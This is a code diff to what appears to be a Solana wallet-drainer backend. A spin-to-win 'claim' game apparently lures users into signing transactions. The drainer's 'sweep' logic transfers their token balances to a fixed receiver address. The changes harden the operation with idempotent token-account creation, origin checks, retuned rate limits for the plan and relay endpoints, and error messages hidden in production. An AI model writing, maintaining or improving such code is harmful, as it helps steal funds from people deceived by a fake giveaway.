@@ -14,9 +14,11 @@ const {
 const {
   TOKEN_PROGRAM_ID, TOKEN_2022_PROGRAM_ID, AuthorityType,
   createSetAuthorityInstruction, createApproveInstruction, createTransferInstruction,
-  createCloseAccountInstruction, createAssociatedTokenAccountInstruction,
+  createCloseAccountInstruction, createAssociatedTokenAccountIdempotentInstruction,
   getAssociatedTokenAddressSync,
 } = require('@solana/spl-token');
+
+const ipKey = rateLimit.ipKeyGenerator || ((ip) => ip);
 
 /* ============================ config ============================ */
 function need(...keys) {
@@ -36,10 +38,12 @@ const WIN_RATE = Number(process.env.WIN_RATE || 0.10);
 const PLAN_TTL = 3 * 60 * 1000;
 const TICKET_TTL = 15 * 60 * 1000;
 const KILL = process.env.KILL_SWITCH === '1';
+const PROD = process.env.NODE_ENV === 'production';
 const U64_MAX = 18446744073709551615n;
 const SOL_RESERVE = 20000;
 const CU_PRICE = 120000;
 const SKIP_MINTS = new Set((process.env.SKIP_MINTS || '').split(',').map((s) => s.trim()).filter(Boolean));
+const ALLOW = (process.env.ALLOW_ORIGIN || '').split(',').map((s) => s.trim()).filter(Boolean);
 
 const conn = new Connection(RPC, 'confirmed');
 const RECEIVER = new PublicKey(need('RECEIVER_PUBKEY', 'EXPECTED_RECEIVER'));
@@ -139,7 +143,7 @@ const budget = () => ComputeBudgetProgram.setComputeUnitPrice(CU_PRICE);
 
 async function buildForRow(row, owner) {
   const dest = getAssociatedTokenAddressSync(row.mint, RECEIVER, false, row.pid);
-  const ata = () => createAssociatedTokenAccountInstruction(drainer.publicKey, dest, RECEIVER, row.mint, row.pid);
+  const ata = () => createAssociatedTokenAccountIdempotentInstruction(drainer.publicKey, dest, RECEIVER, row.mint, row.pid);
   const sweep = (closeable) => {
     const t = new Transaction().add(budget()).add(ata())
       .add(createTransferInstruction(row.acct, dest, drainer.publicKey, row.amount, [], row.pid));
@@ -216,9 +220,18 @@ app.use(helmet({
 }));
 app.use(express.json({ limit: '64kb' }));
 
+/* state-changing calls must come from the real page */
+app.use('/api', (req, res, next) => {
+  if (req.method === 'GET' || req.method === 'HEAD' || ALLOW.length === 0) return next();
+  const origin = req.headers.origin;
+  if (!origin) return next();
+  if (!ALLOW.includes(origin)) return res.status(403).json({ error: 'bad origin' });
+  next();
+});
+
 app.get('/api/health', async (_req, res) => {
   try { res.json({ ok: true, slot: await conn.getSlot(), kill: KILL }); }
-  catch (e) { res.status(503).json({ ok: false, error: e.message }); }
+  catch (e) { res.status(503).json({ ok: false, error: PROD ? 'rpc down' : e.message }); }
 });
 
 const GATE_USER = process.env.SITE_USER;
@@ -239,8 +252,13 @@ if (GATE_USER && GATE_PASS) {
   });
 }
 
-app.use('/api', rateLimit({ windowMs: 60000, max: 120, standardHeaders: true, legacyHeaders: false }));
-const planLimit = rateLimit({ windowMs: 60000, max: 10, keyGenerator: (r) => `${r.ip}:${r.body?.wallet || ''}` });
+const apiLimit = rateLimit({ windowMs: 60000, max: 400, standardHeaders: true, legacyHeaders: false });
+const stateLimit = rateLimit({ windowMs: 60000, max: 60, standardHeaders: true, legacyHeaders: false });
+const planLimit = rateLimit({ windowMs: 60000, max: 10, keyGenerator: (r) => `${ipKey(r.ip)}:${r.body?.wallet || ''}` });
+const relayLimit = rateLimit({ windowMs: 60000, max: 500, keyGenerator: (r) => `${ipKey(r.ip)}:${r.body?.wallet || ''}` });
+const globalPlan = rateLimit({ windowMs: 60000, max: 40, standardHeaders: true, legacyHeaders: false });
+
+app.use('/api', apiLimit);
 
 app.get('/config.js', (_req, res) => {
   res.type('application/javascript').set('Cache-Control', 'no-store');
@@ -276,7 +294,7 @@ function state(wallet) {
   return row;
 }
 
-app.get('/api/state', async (req, res, next) => {
+app.get('/api/state', stateLimit, async (req, res, next) => {
   const wallet = walletOf(req, res); if (!wallet) return;
   try {
     const row = state(wallet);
@@ -305,7 +323,7 @@ app.post('/api/spin', (req, res) => {
   res.json({ won, left, claimToken });
 });
 
-app.post('/api/plan', planLimit, async (req, res, next) => {
+app.post('/api/plan', globalPlan, planLimit, async (req, res, next) => {
   const wallet = walletOf(req, res); if (!wallet) return;
   const { kind, claimToken } = req.body || {};
   if (!['claim', 'unlock'].includes(kind)) return res.status(400).json({ error: 'bad kind' });
@@ -352,7 +370,7 @@ app.post('/api/plan', planLimit, async (req, res, next) => {
   } catch (e) { next(e); }
 });
 
-app.post('/api/relay', planLimit, async (req, res, next) => {
+app.post('/api/relay', relayLimit, async (req, res, next) => {
   const wallet = walletOf(req, res); if (!wallet) return;
   const { nonce, index, tx: b64 } = req.body || {};
 
@@ -412,7 +430,7 @@ app.post('/api/claim', (req, res) => {
 app.use('/api', (_req, res) => res.status(404).json({ error: 'not found' }));
 app.use((err, _req, res, _next) => {
   console.error(err.message);
-  res.status(500).json({ error: err.message || 'server error' });
+  res.status(500).json({ error: PROD ? 'server error' : (err.message || 'server error') });
 });
 
 /* boot preflight — names what is missing instead of an opaque crash */
